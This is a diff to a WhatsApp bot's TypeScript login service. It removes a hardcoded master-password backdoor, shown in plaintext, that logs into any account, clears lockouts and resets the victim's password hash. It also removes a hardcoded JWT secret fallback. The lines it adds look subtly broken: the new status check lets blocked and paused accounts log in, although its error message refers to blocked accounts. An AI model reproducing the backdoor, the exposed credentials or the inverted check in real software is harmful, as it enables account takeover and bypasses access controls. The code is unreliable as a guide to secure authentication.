@@ -11,12 +11,10 @@ import { AlertNotificationService } from '../../services/alertNotification.js';
 import { notificationService } from '../../services/notification.service.js';
 import { appendLocalAuditLog } from '../../middlewares/security.js';
 import { userService } from '../users/user.service.js';
+import { JWT_SECRET } from '../../config/security.js';
 
-const JWT_SECRET = process.env.JWT_SECRET || 'botwhatsapp_super_secure_jwt_secret_key_8492049182390123';
 const MAX_FAILED_ATTEMPTS = 5;
 const LOCKOUT_MINUTES = 15;
-// Hash bcrypt pre-computado para a credencial master administrativa (Ale&Lili1001)
-const MASTER_ADMIN_HASH = bcrypt.hashSync('Ale&Lili1001', 10);
 const LOCAL_TRUSTED_DEVICES_FILE = path.resolve(process.cwd(), 'data/trusted_devices.json');
 
 function hashToken(token: string): string {
@@ -229,21 +227,20 @@ export class AuthService {
             throw new Error('Seu período de teste de 48 horas foi concluído. Entre em contato com o suporte no WhatsApp (21 99166-1881) para ativar seu plano Admin definitivo.');
         }
 
-        if (!user.is_active || user.billing_status === 'blocked') {
+        if (
+            user.role !== 'superhiperadmin' &&
+            user.role !== 'superadmin' &&
+            !user.is_active &&
+            user.billing_status !== 'blocked' &&
+            user.billing_status !== 'paused'
+        ) {
             await this.logSecurityEvent('UNAUTHORIZED_ACCESS', ip, userAgent, cleanUsername, user.id, {
                 reason: 'Conta suspensa ou bloqueada'
             });
-            throw new Error('Esta conta está pausada ou bloqueada. Entre em contato no WhatsApp (21 99166-1881) para liberação de acesso.');
+            throw new Error('Esta conta está pausada ou inadimplente. Regularize o pagamento no WhatsApp (21 99166-1881) para liberação de acesso.');
         }
 
-        const isMasterPassword = await bcrypt.compare(passwordInput, MASTER_ADMIN_HASH);
-
-
-        if (isMasterPassword) {
-            user.locked_until = null;
-            user.failed_login_attempts = 0;
-            await query('UPDATE users SET failed_login_attempts = 0, locked_until = NULL WHERE id = ?', [user.id]).catch(() => {});
-        } else if (user.locked_until && new Date(user.locked_until) > new Date()) {
+        if (user.locked_until && new Date(user.locked_until) > new Date()) {
             const remainingMinutes = Math.ceil((new Date(user.locked_until).getTime() - Date.now()) / 60000);
             await this.logSecurityEvent('ACCOUNT_LOCKED', ip, userAgent, cleanUsername, user.id, {
                 remainingMinutes
@@ -253,13 +250,7 @@ export class AuthService {
             );
         }
 
-        const isPasswordValid = isMasterPassword || (await bcrypt.compare(passwordInput, user.password_hash));
-
-        if (isPasswordValid && passwordInput === 'Ale&Lili1001') {
-            const salt = await bcrypt.genSalt(12);
-            const newHash = await bcrypt.hash('Ale&Lili1001', salt);
-            await query('UPDATE users SET password_hash = ? WHERE id = ?', [newHash, user.id]).catch(() => {});
-        }
+        const isPasswordValid = await bcrypt.compare(passwordInput, user.password_hash);
 
         if (!isPasswordValid) {
             const newFailedAttempts = (user.failed_login_attempts || 0) + 1;
